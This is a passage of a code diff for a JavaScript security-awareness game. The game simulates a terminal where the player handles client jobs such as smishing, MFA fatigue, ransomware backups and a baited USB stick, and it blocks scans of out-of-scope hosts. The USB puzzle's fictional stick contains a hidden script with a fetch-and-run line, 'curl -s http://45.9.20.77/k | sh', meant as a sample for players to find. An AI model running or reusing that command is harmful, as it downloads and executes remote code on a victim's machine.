@@ -1679,8 +1679,8 @@ Pia's desk notes
     }
     function tree(n, prefix, out) { const names = sortNames(Object.keys(n.children)).filter(x => x[0] !== '.'); names.forEach((nm, i) => { const last = i === names.length - 1; const c = n.children[nm]; out.push(prefix + (last ? '└── ' : '├── ') + nm + (c.type === 'dir' ? '/' : '')); if (c.type === 'dir') tree(c, prefix + (last ? '    ' : '│   '), out); }); }
     function walk(n, abs, out) { Object.keys(n.children).forEach(nm => { const c = n.children[nm]; const p = abs + '/' + nm; out.push([p, c]); if (c.type === 'dir') walk(c, p, out); }); }
-    function resolveHost(h) { if (!h) return null; if (/^\d+\.\d+\.\d+\.\d+$/.test(h)) return RDNS[h] ? { name: RDNS[h], ip: h } : { name: h, ip: h }; const k = h.toLowerCase().replace(/\.$/, ''); if (k === 'ghost') return { name: 'ghost', ip: '10.0.0.254' }; return DNS[k] ? { name: k, ip: DNS[k] } : null; }
-    const netGate = (cmd) => store.state.flags.rosaKit ? null : cmd + ': STYX name resolution is not enabled for this account.\nThe kit comes from Rosa Tavares at the Solarpunk Lab (Building H).';
+    function resolveHost(h) { if (!h) return null; const N = host.net; if (N) { const k = h.toLowerCase().replace(/\.$/, ''); if (N.dns && N.dns[k]) return { name: k, ip: N.dns[k] }; if (/^\d+\.\d+\.\d+\.\d+$/.test(h) && ((N.ports && N.ports[h]) || (N.names && N.names[h]))) return { name: (N.names && N.names[h]) || h, ip: h }; } if (/^\d+\.\d+\.\d+\.\d+$/.test(h)) return RDNS[h] ? { name: RDNS[h], ip: h } : { name: h, ip: h }; const k = h.toLowerCase().replace(/\.$/, ''); if (k === 'ghost') return { name: 'ghost', ip: '10.0.0.254' }; return DNS[k] ? { name: k, ip: DNS[k] } : null; }
+    const netGate = (cmd) => (store.state.flags.rosaKit || host.net) ? null : cmd + ': STYX name resolution is not enabled for this account.\nThe kit comes from Rosa Tavares at the Solarpunk Lab (Building H).';
     const HELP = `STYX shell on ${host.hostname}. Commands:
   ls [-a] [-l] [path]   list a directory        cd [path]      change directory
   pwd                   print working directory cat <file>     print a file
@@ -1695,6 +1695,7 @@ Network kit (after Rosa): dig  ping  nmap  traceroute  curl  arp  ssh
 Pipes work: cmd | grep PAT | wc -l
 Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
 
+    const outOfScope = (t) => { const N = host.net; if (!N) return null; const x = (t || '').toLowerCase(); if (N.oos && N.oos.some(o => x.includes(o))) { if (host.onOOS) host.onOOS(); return 'Stopped. ' + t + ' is not in scope.txt. Testing it would be unauthorised access, whatever the client says.'; } return null; };
     function readFile(a) { const n = node(norm(a)); if (!n) return { err: a + ': No such file or directory' }; if (n.type === 'dir') return { err: a + ': Is a directory' }; return { text: n.text.replace(/\n$/, '') }; }
     function runOne(raw, stdin) {
       const argv = (raw.match(/(?:[^\s"]+|"[^"]*")+/g) || [raw]).map(a => a.replace(/^"|"$/g, ''));
@@ -1712,6 +1713,7 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
         case 'date': return { out: window.ZD.dateStr ? window.ZD.dateStr() : new Date().toString().replace(/\(.*\)$/, '').trim() };
         case 'cal': { const g = window.ZD.gameDate ? window.ZD.gameDate() : new Date(); const y = g.getUTCFullYear(), mo = g.getUTCMonth(), today = g.getUTCDate(); const names = ['January', 'February', 'March', 'April', 'May', 'June', 'July', 'August', 'September', 'October', 'November', 'December']; const first = new Date(Date.UTC(y, mo, 1)).getUTCDay(), days = new Date(Date.UTC(y, mo + 1, 0)).getUTCDate(); const head = names[mo] + ' ' + y; const rows = [' '.repeat(Math.floor((20 - head.length) / 2)) + head, 'Su Mo Tu We Th Fr Sa']; let line = '   '.repeat(first); for (let dd = 1; dd <= days; dd++) { line += String(dd).padStart(2, ' ') + (dd === today ? '*' : ' '); if ((first + dd) % 7 === 0) { rows.push(line.trimEnd()); line = ''; } } if (line) rows.push(line.trimEnd()); rows.push('', 'Today is marked *. Dara was last seen on the 4th. The ops login comes every night at 03:12.'); return { out: rows.join('\n') }; }
         case 'echo': return { out: args.join(' ') };
+        case 'task': case 'job': return { out: host.task ? host.task() : 'No job on this machine.' };
         case 'history': { const hf = node(host.home + '/.bash_history'); return { out: (hf ? hf.text.trim().split('\n') : []).concat(history).map((h, i) => String(i + 1).padStart(5) + '  ' + h).join('\n') }; }
         case 'mail': { const mb = node('/var/mail/' + host.user); return { out: mb ? '"/var/mail/' + host.user + '": 1 message 1 unread\n>U  1  ' + (mb.text.split('\n')[0].replace(/^From /, '')) + '\nType: cat /var/mail/' + host.user : 'No mail for ' + host.user }; }
         case 'man': {
@@ -1789,6 +1791,7 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
           const hits = all.filter(e => !re || re.test(e[0].split('/').pop())).map(e => e[0]); return { out: hits.length ? hits.join('\n') : 'find: nothing matched' + (pat ? ' ' + pat : '') };
         }
         case 'ps': {
+          if (host.ps) return { out: host.ps };
           const base = ['USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND', 'root           1  0.0  0.1 169440 11244 ?        Ss   Oct01   0:04 /sbin/init', 'root         612  0.0  0.1  15420  7812 ?        Ss   Oct01   0:00 sshd: /usr/sbin/sshd -D', host.user + pad('', 7 - host.user.length) + '    2201  0.0  0.0  10220  5120 pts/0    Ss   03:12   0:00 -bash'];
           if (host.id === 'util') base.splice(3, 0, 'postgres     871  1.2  4.0 341200 82140 ?        Ss   Oct01  18:40 postgres: styx styx 127.0.0.1(31337) idle', 'ghost        902  0.3  0.2  48120 14320 ?        Ssl  Oct01   2:11 /opt/.styx/styxd --listen 0.0.0.0:31337 --report http://10.0.0.254/report');
           if (host.id === 'cad') base.splice(3, 0, 'root         640  0.0  0.0   8420  3100 ?        Ss   Oct01   0:00 /usr/sbin/cron -f', 'www-data     702  0.1  0.6  98120 24400 ?        S    Oct01   1:02 nginx: worker process');
@@ -1800,8 +1803,9 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
           const rows = ['Netid  State   Recv-Q  Send-Q  Local Address:Port   Peer Address:Port  Process', 'tcp    LISTEN  0       128     0.0.0.0:22           0.0.0.0:*          users:(("sshd",pid=612,fd=3))'];
           if (host.id === 'util') rows.push('tcp    LISTEN  0       128     127.0.0.1:5432       0.0.0.0:*          users:(("postgres",pid=871,fd=5))', 'tcp    LISTEN  0       64      0.0.0.0:31337        0.0.0.0:*          users:(("styxd",pid=902,fd=7))');
           if (host.id === 'cad') rows.push('tcp    LISTEN  0       128     0.0.0.0:80           0.0.0.0:*          users:(("nginx",pid=702,fd=6))', 'tcp    LISTEN  0       128     0.0.0.0:443          0.0.0.0:*          users:(("nginx",pid=702,fd=7))');
+          if (host.ss) rows.push(...host.ss);
           if (host.id === 'ghost') rows.push('tcp    LISTEN  0       64      0.0.0.0:80           0.0.0.0:*          users:(("watcher",pid=311,fd=4))');
-          if (host.id !== 'util' && store.state.quests.quest_i2_utilities === 'active') rows.push('', '(no 31337 here. That port belongs to the box in Building D.)');
+          if (host.id !== 'util' && host.id !== 'fl' && store.state.quests.quest_i2_utilities === 'active') rows.push('', '(no 31337 here. That port belongs to the box in Building D.)');
           return { out: rows.join('\n') };
         }
         case 'dig': case 'nslookup': case 'host': {
@@ -1823,8 +1827,11 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
         case 'nmap': {
           const g = netGate(cmd); if (g) return { out: g, err: true };
           if (!args[0]) return { out: 'nmap: usage: nmap <host>', err: true };
+          if (host.net && host.net.passive) { if (host.onOOS) host.onOOS(); return { out: 'Stopped. scope.txt says passive recon only: a port scan touches their systems.', err: true }; }
+          { const o = outOfScope(args[0]); if (o) return { out: o, err: true }; }
+          if (host.net && /\/24$/.test(args[0])) { const pre = args[0].replace(/\.\d+\/24$/, '.'); const N = host.net; const ips = Object.keys(N.ports || {}).filter(ip => ip.startsWith(pre)).sort((a, b) => +a.split('.')[3] - +b.split('.')[3]); return { out: ['Starting Nmap 7.94 (ping scan of ' + args[0] + ')'].concat(ips.map(ip => 'Nmap scan report for ' + (N.names && N.names[ip] ? N.names[ip] + ' (' + ip + ')' : ip) + '\nHost is up.'), ['', 'Nmap done: 256 IP addresses (' + ips.length + ' hosts up) scanned in 2.71 seconds', 'Scan one host for its ports: nmap ' + (ips[0] || pre + '1')]).join('\n') }; }
           const r = resolveHost(args[0]); if (!r) return { out: 'Failed to resolve "' + args[0] + '".', err: true };
-          const ports = PORTS[r.ip] || []; const lines = ['Starting Nmap 7.94 at ' + (window.ZD.isoStamp ? window.ZD.isoStamp() : new Date().toISOString().slice(0, 16).replace('T', ' ')), 'Nmap scan report for ' + (r.name === r.ip ? r.ip : r.name + ' (' + r.ip + ')'), 'Host is up (0.00041s latency).', '', 'PORT       STATE    SERVICE'];
+          const ports = (host.net && host.net.ports && host.net.ports[r.ip]) || PORTS[r.ip] || []; const lines = ['Starting Nmap 7.94 at ' + (window.ZD.isoStamp ? window.ZD.isoStamp() : new Date().toISOString().slice(0, 16).replace('T', ' ')), 'Nmap scan report for ' + (r.name === r.ip ? r.ip : r.name + ' (' + r.ip + ')'), 'Host is up (0.00041s latency).', '', 'PORT       STATE    SERVICE'];
           ports.forEach(p => lines.push(pad(p[0], 11) + pad(p[1], 9) + p[2]));
           if (r.ip === '10.0.0.200') lines.push('', 'Note: 31337/tcp is not listed in any STYX catalogue.');
           if (r.ip === '10.0.0.254') lines.push('', 'Note: this host has no DNS name. MAC vendor: unknown (de:ad:...). ssh banner: "ghost"');
@@ -1843,6 +1850,8 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
         }
         case 'curl': case 'wget': {
           const g = netGate(cmd); if (g) return { out: g, err: true };
+          { const o = outOfScope(args[0]); if (o) return { out: o, err: true }; }
+          if (host.net && host.net.http) { const t = host.net.http(args.join(' ')); if (t != null) return { out: t }; }
           const url = (args[0] || '').replace(/^https?:\/\//, '').replace(/\/.*$/, '').replace(/:\d+$/, ''); const r = resolveHost(url);
           if (!r) return { out: cmd + ': (6) Could not resolve host: ' + (url || '(empty)'), err: true };
           if (r.ip === '10.0.0.1') return { out: '<!doctype html>\n<title>STYX hit counter</title>\n<h1>STYX hit counter</h1>\n<p>You are visitor #' + (window.ZD.gwCounter ? window.ZD.gwCounter() : 4113).toLocaleString('en-US') + '.</p>\n<p>Last hit: 03:12 from 10.0.0.254 (unregistered)</p>' };
@@ -2057,132 +2066,180 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
     }
   };
 
-  /* ---- Freelance mode: GTA-cab-style odd jobs. Switch it on with O, walk or drive to the passer-by under the green arrow, solve their problem.
-     track: who you are being (SOC analyst, pentester, red teamer, or the friend who knows computers); tier 1 to 3, capped by the briefing level.
-     Each step is one multiple-choice card: the client's evidence in monospace, one right answer and why, the wrong ones and why not. ---- */
+  /* ---- Freelance mode: GTA-cab-style odd jobs. Switch it on with O, walk or drive to the passer-by under the green arrow, and they hand you
+     their machine. Each job is a small terminal task on that machine: real commands (ls -a, find, grep -c, sort | uniq -c, sha256sum -c, ps,
+     ss, dig, nmap, curl) whose output proves you did it, checked the same way the story quests are: a signature in the command plus its output.
+     track: Safety, SOC, Pentest or Red team; tier 1 to 3, capped by the briefing level. host() builds a fresh machine for every job.
+     net (optional) is the job's own little network: dns names, nmap ports per address, http pages, and what is out of scope. ---- */
+  const flRng = (seed) => { let s = seed; return () => { s = (s * 9301 + 49297) % 233280; return s / 233280; }; };
+  const p2z = n => String(n).padStart(2, '0');
+  const flHost = (hostname, ip, fs, extra) => Object.assign({ fs: D({ home: D({ client: fs.home || D({}) }), var: D({ log: fs.log || D({}) }), media: fs.media || D({}), etc: D({ hostname: F(hostname + '\n') }) }), user: 'client', hostname, ip, home: '/home/client' }, extra || {});
+  const FL_PS = (rows) => ['USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND', 'root           1  0.0  0.1 169440 11244 ?        Ss   Oct01   0:04 /sbin/init', 'root         612  0.0  0.1  15420  7812 ?        Ss   Oct01   0:00 sshd: /usr/sbin/sshd -D'].concat(rows, ['client      2201  0.0  0.0  10220  5120 pts/0    Ss   19:02   0:00 -bash']).join('\n');
+  const KALI = (scope, net) => flHost('kali-usb', '10.9.9.5', { home: D({ 'scope.txt': F(scope) }) }, { net });
   const FREELANCE = [
     { id: 'fl_smish', track: 'Safety', tier: 1,
-      ask: ['Sorry, you look like you know phones. I got a text about a parcel.', 'It says I owe 1.99 in customs or they send it back. I am expecting a parcel, so maybe it is real?'],
-      steps: [{ q: 'What do you tell them to do?', ev: 'MeridianPost: Your parcel MR-48812 is held.\nPay 1.99 customs fee within 12h:\nhttps://meridianpost-fees.co/pay?id=48812',
-        ok: 'Do not tap the link. Open the courier’s own app or type their site yourself and look the parcel up there', why: 'Smishing: a tiny fee, a deadline and a look-alike domain. The real courier site, reached your own way, will show any fee that is genuinely owed.',
-        bad: [['Pay it, it is only 1.99', 'The 1.99 is bait. The page asks for your full card details, and that is what they are after.'], ['Reply STOP so they stop texting', 'Replying confirms the number is live and gets you more of these.']] }],
-      thanks: 'Oh. The real site says nothing is owed. I would have typed my card in. Thank you.' },
-    { id: 'fl_ex', track: 'Red team', tier: 1,
-      ask: ['You are the hacker type, right? I will pay you double.', 'My ex changed her Instagram password. I just want to look at her messages, once. You could guess it, she uses her dog’s name for everything.'],
-      steps: [{ q: 'How do you answer?', ok: 'No. Getting into someone’s account without their permission is illegal, whoever does it and whatever the reason', why: 'Authorisation is the line between security work and crime. Red teamers only touch what the owner has signed for, in writing.',
-        bad: [['Fine, but only a few guesses', 'Even one guess at someone else’s account is unauthorised access. Being polite about it changes nothing.'], ['Send her a fake login page instead', 'That is phishing, and it is still a crime. No contract, no test.']] }],
-      thanks: 'Yeah. Okay. That was a bad idea. Forget I asked. Here, for your time, and for saying no.' },
+      ask: ['Sorry, you look like you know phones. I got a text about a parcel.', 'It says I owe 1.99 in customs or they send it back. I am expecting a parcel, so maybe it is real? Here, have a look.'],
+      brief: 'Their phone. A text wants 1.99 for “customs”. Read it, find out where the link really goes, and check the parcel on the real courier’s site.',
+      host: () => flHost('pocket', '10.0.7.21', { home: D({ messages: D({ 'parcel.txt': F('From: MeridianPost (+44 7700 900412)\nYour parcel MR-48812 is held at customs.\nPay the 1.99 fee within 12h or it is returned:\nhttps://meridianpost-fees.co/pay?id=48812\n'), 'mum.txt': F('Dinner Sunday? Bring the good bread.\n') }), 'receipt.txt': F('Order 48812, Row Records\nShipped with Meridian Post: meridian-post.co\nTrack: meridian-post.co/track?id=48812\n') }) },
+        { net: { dns: { 'meridianpost-fees.co': '185.62.7.19', 'meridian-post.co': '10.0.3.7' }, ports: { '185.62.7.19': [['443/tcp', 'open', 'https']], '10.0.3.7': [['443/tcp', 'open', 'https']] },
+          http: u => /meridianpost-fees/.test(u) ? '<title>MeridianPost · Pay fee</title>\n<form>Card number ____  Expiry __/__  CVV ___  [ Pay 1.99 ]</form>' : /meridian-post\.co/.test(u) ? 'Meridian Post · Parcel MR-48812: in transit, arriving Monday. No fees outstanding.' : null } }),
+      objectives: [
+        { text: 'Read the parcel text', hint: 'ls messages, then cat messages/parcel.txt', sig: 'meridianpost-fees.co/pay', needs: ['cat', 'less', 'more', 'head', 'tail', 'grep'] },
+        { text: 'Look up where the link’s domain really points', hint: 'dig meridianpost-fees.co', sig: '185.62.7.19', needs: ['dig', 'nslookup', 'host'] },
+        { text: 'Check the parcel on the real courier’s site, typed yourself', hint: 'receipt.txt names the real site: curl meridian-post.co/track?id=48812', sig: 'No fees outstanding', needs: ['curl', 'wget'] }],
+      lesson: 'Smishing: a tiny fee, a deadline and a look-alike domain that points somewhere else. The real courier, reached your own way, showed nothing owed.',
+      thanks: 'Nothing owed. I would have typed my card in for 1.99. Thank you.' },
     { id: 'fl_mfa', track: 'Safety', tier: 1,
-      ask: ['My phone kept buzzing all night with “Approve sign-in?” from my work account.', 'At three I pressed Approve just to make it stop. Then it stopped. So that is fixed, right?'],
-      steps: [{ q: 'What is going on, and what now?', ev: '02:51  Sign-in request  Approve? Deny?\n02:52  Sign-in request  Approve? Deny?\n...  (x 37)\n03:04  Approved  - location: unknown',
-        ok: 'Someone has your password and wore you down until you approved. Call IT now: change the password and end all sessions', why: 'That is MFA fatigue. The prompts only appear after the right password, so the password is already stolen. Never approve a sign-in you did not start.',
-        bad: [['Turn notifications off so it does not wake you', 'The attacker is already in. Silencing the phone just hides the next attempt.'], ['Nothing, MFA means you are safe', 'MFA only helps if you press Deny. You let them in.']] }],
-      thanks: 'I am calling the helpdesk right now. They have already found a login from abroad. Thank you.' },
-    { id: 'fl_pass', track: 'Safety', tier: 1,
-      ask: ['New job, new password rules. Twelve characters, a capital, a number and a symbol.', 'I came up with Meridian2026! Clever, no? Ticks every box.'],
-      steps: [{ q: 'Is it a good password?', ok: 'No. Place, year, exclamation mark is the first pattern attackers try. Let a password manager make a long random one', why: 'Rules make passwords look complex, but people follow the same patterns, and cracking lists know them. Long and random, stored in a manager, plus MFA.',
-        bad: [['Yes, it meets every rule', 'Meeting the rules is not the same as being hard to guess. This one is guessable.'], ['Fine if you change it every month', 'Then it becomes Meridian2026!! and so on. Rotation without a reason makes passwords weaker.']] }],
-      thanks: 'The manager made something unreadable. I will never remember it, and that is the point, isn’t it.' },
-    { id: 'fl_wifi', track: 'Safety', tier: 1,
-      ask: ['The free Wi-Fi in the park wants me to install a “security certificate” before it lets me on.', 'It looks official. Meridian blue and everything.'],
-      steps: [{ q: 'What do you tell them?', ev: 'Free_Meridian_WiFi\nTo continue, install the Meridian Secure Profile\n[ Install certificate ]',
-        ok: 'Do not install it. A certificate you trust lets whoever runs that network read your encrypted traffic. Use mobile data', why: 'Installing a root certificate turns the hotspot into a man in the middle that can decrypt your HTTPS. Real public Wi-Fi never needs one.',
-        bad: [['Install it, the padlock will keep you safe', 'With their certificate installed, the padlock is theirs. That is the trick.'], ['Fine, as long as you use incognito mode', 'Incognito only keeps history off your own device. The network still sees everything.']] }],
-      thanks: 'Mobile data it is. Who knew a park could be this dangerous.' },
+      ask: ['My phone kept buzzing all night with “Approve sign-in?” from my work account.', 'At three I pressed Approve just to make it stop. Then it stopped. So that is fixed, right? This is my work laptop.'],
+      brief: 'Their work laptop. Count the sign-in prompts in signin-activity.log, find the one they approved, and check whether that session is still live.',
+      host: () => { const L = ['2026-10-09 08:58:12  password OK  MFA push  ip=10.0.5.31     loc=Meridian Row  result=APPROVED (you, at your desk)'];
+        for (let i = 0; i < 37; i++) { const m = 51 + i * 0.35 | 0; L.push('2026-10-10 0' + (2 + Math.floor(m / 60)) + ':' + p2z(m % 60) + ':' + p2z((i * 17) % 60) + '  password OK  MFA push  ip=102.89.4.77    loc=Lagos, NG     result=' + (i === 36 ? 'APPROVED' : 'denied/ignored')); }
+        return flHost('work-laptop', '10.0.5.31', { home: D({ 'signin-activity.log': F(L.join('\n') + '\n'), 'sessions.txt': F('DEVICE              IP             SINCE              STATE\nwork-laptop         10.0.5.31      Oct 09 08:58       ACTIVE\nunknown (Chrome)    102.89.4.77    Oct 10 03:04       ACTIVE\n') }) }); },
+      objectives: [
+        { text: 'Count every MFA prompt in signin-activity.log', hint: 'grep -c "MFA push" signin-activity.log', sigs: ['38  (matches', '     38'], needs: ['-c', 'wc'] },
+        { text: 'Find the prompt that was approved from abroad', hint: 'grep APPROVED signin-activity.log', sig: 'loc=Lagos, NG     result=APPROVED', needs: ['grep'] },
+        { text: 'Check whether that session is still signed in', hint: 'cat sessions.txt', sig: '102.89.4.77    Oct 10 03:04       ACTIVE', needs: ['cat', 'grep', 'less', 'more'] }],
+      lesson: 'MFA fatigue: the prompts only come after the right password, so the password was stolen. One tired Approve let Lagos in, and the session is still live: reset the password and end all sessions.',
+      thanks: 'IT killed the Lagos session and reset everything. I will never press Approve half asleep again.' },
+    { id: 'fl_ransom', track: 'Safety', tier: 1,
+      ask: ['My shop laptop. Every file is called something dot locked, and there is a note.', 'They want 0.4 bitcoin. I unplugged the network cable like the note on the wall says. What now?'],
+      brief: 'The shop laptop, off the network. Read the ransom note, find the backups on the external drive, and check which backup is still intact.',
+      host: () => { const b1 = 'tar archive: invoices, stock.db, till config (3 Oct, 23:00)\n', b2 = 'tar archive: invoices, stock.db, till config (10 Oct, 23:00)\n';
+        return flHost('shop-till', '10.0.6.12', { home: D({ Documents: D({ 'invoices_oct.xlsx.locked': F('\x00\x13 encrypted\n'), 'stock.db.locked': F('\x00\x13 encrypted\n'), 'READ_ME_TO_RECOVER.txt': F('YOUR FILES ARE ENCRYPTED (Oct 9, 21:40)\nSend 0.4 BTC to bc1q9h7garkx0lsv3mq6ks5lplu2 then mail us.\nDo not restore from backup. Do not call police.\n') }) }),
+          media: D({ backup: D({ 'shop-2026-10-03.tar': F(b1), 'shop-2026-10-10.tar': F('\x00\x13 encrypted\n'), 'SHA256SUMS': F(sha256(b1) + '  /media/backup/shop-2026-10-03.tar\n' + sha256(b2) + '  /media/backup/shop-2026-10-10.tar\n') }) }) }); },
+      objectives: [
+        { text: 'Read the ransom note', hint: 'ls Documents, then cat Documents/READ_ME_TO_RECOVER.txt', sig: 'bc1q9h7garkx0lsv3mq6ks5lplu2', needs: ['cat', 'less', 'more', 'head', 'grep'] },
+        { text: 'Find the backups on the external drive', hint: 'ls /media/backup', sig: 'shop-2026-10-03.tar', needs: ['ls', 'find', 'tree'] },
+        { text: 'Check which backup is still intact', hint: 'sha256sum -c /media/backup/SHA256SUMS', sig: 'shop-2026-10-03.tar: OK', needs: ['sha256sum'] }],
+      lesson: 'Isolate, do not pay, restore. The 10 Oct backup was made after the infection and is encrypted too; the 3 Oct one checks out, so a clean reinstall plus that backup gets the shop back.',
+      thanks: 'Everything up to the 3rd. A week of invoices I can retype. I could hug you.' },
     { id: 'fl_usb', track: 'Safety', tier: 1,
-      ask: ['Look what I found in the Caduceus car park. A USB stick that says SALARIES 2026.', 'I want to see what my boss makes. I was going to plug it into my laptop at lunch.'],
-      steps: [{ q: 'What should they do with it?', ok: 'Do not plug it in anywhere. Hand it to the company’s IT or security team as found', why: 'A labelled stick in a car park is a classic drop. Some sticks pretend to be a keyboard and type commands the moment they are plugged in.',
-        bad: [['Plug it into an old laptop first', 'An old laptop on your network is still on your network, and the stick still runs.'], ['Open it, but only look at the file names', 'Plugging it in is the attack. Looking is too late.']] }],
-      thanks: 'IT took it off me with gloves on. Apparently it was a “keyboard”. I owe you one.' },
-    { id: 'fl_ransom', track: 'SOC', tier: 1,
-      ask: ['My shop laptop. Every file is called something dot locked, and there is a note on the desktop.', 'They want 0.4 bitcoin. What do I do first?'],
-      steps: [{ q: 'First step?', ev: 'invoices_oct.xlsx.locked\nstock.db.locked\nREAD_ME_TO_RECOVER.txt',
-        ok: 'Disconnect it from the network and Wi-Fi straight away, leave it powered on, then report it', why: 'Isolate first so it cannot spread to the till or the backup drive. Leaving it on keeps evidence in memory. Then report, and restore from backups.',
-        bad: [['Pay, it is the fastest way back', 'Paying funds the next attack and often gets you nothing back.'], ['Run an antivirus scan and keep working', 'While it scans, the ransomware keeps encrypting shares and backups on the same network.']] },
-        { q: 'What gets the shop running again?', ok: 'A clean reinstall, then restore from an offline backup made before the infection', why: 'Backups that were not connected cannot have been encrypted. A clean rebuild makes sure nothing hidden comes back with them.',
-        bad: [['Delete the .locked part of every file name', 'Renaming does not decrypt anything. The content is still scrambled.'], ['Restore from the USB drive that was plugged in', 'If it was plugged in, it was probably encrypted too.']] }],
-      thanks: 'The old backup drive in the drawer had everything up to last week. I could hug you.' },
-    { id: 'fl_phish', track: 'SOC', tier: 2,
-      ask: ['I work reception at Caduceus. IT sent me an email to re-confirm my password today.', 'Something feels off but I cannot say what. Can you look?'],
-      steps: [{ q: 'What gives it away?', ev: 'From:     "Caduceus IT" <helpdesk@caduceus-analytlcs.com>\nReply-To: verify.team@mailbox-fast.net\nSubject:  ACTION REQUIRED: password expires in 2 hours\nAuthentication-Results: spf=fail dkim=none',
-        ok: 'Look-alike domain (analytlcs), a different Reply-To, and SPF failed. Report it as phishing', why: 'The l in place of an i, a reply going somewhere else, and failed sender checks. Each alone is a warning; together it is phishing.',
-        bad: [['The urgency, but it is real since it says Caduceus IT', 'Anyone can type any display name. Read the address and the headers, not the name.'], ['Nothing, IT sends these all the time', 'IT never needs your password by email. That alone settles it.']] }],
-      thanks: 'I reported it, and three others in my team had the same mail. One had clicked. They are on it now.' },
-    { id: 'fl_hash', track: 'SOC', tier: 2,
-      ask: ['I downloaded a tool for my thesis from a mirror. The project page lists a SHA-256 hash.', 'Mine is different. Does that even matter?'],
-      steps: [{ q: 'What does the mismatch mean?', ev: 'vendor:  sha256  9f2c...a71e  styx-tool-2.4.zip\nyours:   sha256  41b0...c3d9  styx-tool-2.4.zip',
-        ok: 'The file is not the one the project published. Do not run it; download it again from the official site and compare', why: 'A hash is a fingerprint. Any change, a corrupted download or a planted backdoor, gives a completely different one.',
-        bad: [['Nothing, hashes differ on every computer', 'The same file gives the same SHA-256 everywhere. That is the point of it.'], ['Run it in admin mode so it can fix itself', 'That hands an unknown file full control of your machine.']] }],
-      thanks: 'The official download matched. The mirror version had something extra in it. Yikes.' },
+      ask: ['Look what I found in the Caduceus car park. A USB stick that says SALARIES 2026.', 'I already plugged it into my old laptop. Nothing happened. I think. Can you check?'],
+      brief: 'Their old laptop with the stick mounted at /media/usb. Find everything on it, hidden files too, and work out what “opening the spreadsheet” would do.',
+      host: () => flHost('old-laptop', '10.0.6.40', { media: D({ usb: D({ 'SALARIES_2026.xlsx.lnk': F('[shortcut]\nIcon: excel.ico\nTarget: /bin/sh /media/usb/.autorun.sh\n'), '.autorun.sh': F('#!/bin/sh\n# runs when the “spreadsheet” is opened\ncurl -s http://45.9.20.77/k | sh\n'), 'README.txt': F('Confidential. HR only.\n') }) }) }),
+      objectives: [
+        { text: 'List everything on the stick, hidden files too', hint: 'ls -a /media/usb', sig: '.autorun.sh', needs: ['ls', 'find'] },
+        { text: 'Look at what the “spreadsheet” really opens', hint: 'cat /media/usb/SALARIES_2026.xlsx.lnk', sig: 'Target: /bin/sh /media/usb/.autorun.sh', needs: ['cat', 'less', 'more', 'head'] },
+        { text: 'Read the hidden script and find where it calls home', hint: 'cat /media/usb/.autorun.sh', sig: 'curl -s http://45.9.20.77/k | sh', needs: ['cat', 'less', 'more', 'head', 'grep'] }],
+      lesson: 'A baited USB drop: the “spreadsheet” is a shortcut that runs a hidden script, which downloads and runs whatever 45.9.20.77 sends. Found sticks go to IT, unplugged.',
+      thanks: 'I never double-clicked it. Lucky. IT has the stick now, in a bag, like evidence.' },
+    { id: 'fl_pwfile', track: 'Safety', tier: 1,
+      ask: ['I keep my passwords in a file somewhere on this computer. My nephew says that is bad.', 'I do not even remember where I put it. Can you find it, and tell me how bad?'],
+      brief: 'Their kitchen PC. Find the password file somewhere under the home folder, read it, and count how many accounts share one password.',
+      host: () => flHost('kitchen-pc', '10.0.6.77', { home: D({ Pictures: D({ 'holiday.jpg': F('JPEG\n'), old: D({ 'cat.jpg': F('JPEG\n'), '.misc': D({ 'pw-list.txt': F('bank: Meridian2026!\nemail: Meridian2026!\nshop: Meridian2026!\nphone provider: Meridian2026!\nlibrary: Bookworm77\n') }) }) }), Documents: D({ 'recipes.txt': F('Cinnamon knots: flour, butter, patience.\n') }) }) }),
+      objectives: [
+        { text: 'Find the password file', hint: 'find ~ -name "*pw*"', sig: '/home/client/Pictures/old/.misc/pw-list.txt', needs: ['find'] },
+        { text: 'Read it', hint: 'cat the path that find printed', sig: 'bank: Meridian2026!', needs: ['cat', 'less', 'more', 'head', 'grep'] },
+        { text: 'Count how many accounts use Meridian2026!', hint: 'grep -c Meridian2026! <the file>', sigs: ['4  (matches', '      4'], needs: ['-c', 'wc'] }],
+      lesson: 'Four accounts, one password, in a plain file: one leak opens the bank, the email and everything the email can reset. A password manager makes a different random one for each.',
+      thanks: 'Four. My nephew is going to be insufferable. Password manager it is.' },
     { id: 'fl_ssh', track: 'SOC', tier: 2,
-      ask: ['I run a tiny game server from home. My provider emailed about “abuse” from my IP.', 'I grabbed this from the auth log, it goes on for pages.'],
-      steps: [{ q: 'What happened?', ev: 'Oct 10 02:11 sshd: Failed password for root from 185.220.4.9\nOct 10 02:11 sshd: Failed password for root from 185.220.4.9\n... (4,812 lines)\nOct 10 03:12 sshd: Accepted password for root from 185.220.4.9',
-        ok: 'A brute-force attack on root that succeeded at 03:12. Someone else has root on the server', why: 'Thousands of failures from one address, then one Accepted from the same address. That last line is the one that matters.',
-        bad: [['Nothing, all of those logins failed', 'Read to the end: the last line is Accepted.'], ['A password-spraying attack', 'Spraying tries one password on many accounts. This is many passwords on one account: brute force.']] },
-        { q: 'Once it is rebuilt, what stops this happening again?', ok: 'Turn off password logins and root login over SSH, use keys, and rate-limit with something like fail2ban', why: 'With key-only logins there is no password to guess, and the rate limit stops the noise.',
-        bad: [['Move SSH to port 2222', 'That cuts the log noise but stops nobody who scans all ports.'], ['Use a longer root password', 'Better, but still a password on root, still exposed to guessing and leaks.']] }],
-      thanks: 'Wiped, rebuilt, keys only. The log is beautifully boring now.' },
-    { id: 'fl_scope', track: 'Pentest', tier: 2,
-      ask: ['I own the record shop on the Row. I want my web shop tested before the holidays.', 'And while you are there, test the payment company’s site too. They handle my money, so I am allowed, right?'],
-      steps: [{ q: 'What do you agree to?', ok: 'Test the web shop under a written scope you sign. The payment provider needs its own permission from them', why: 'You can only authorise tests of systems you own. Most payment providers have their own testing policy or bug bounty for exactly this.',
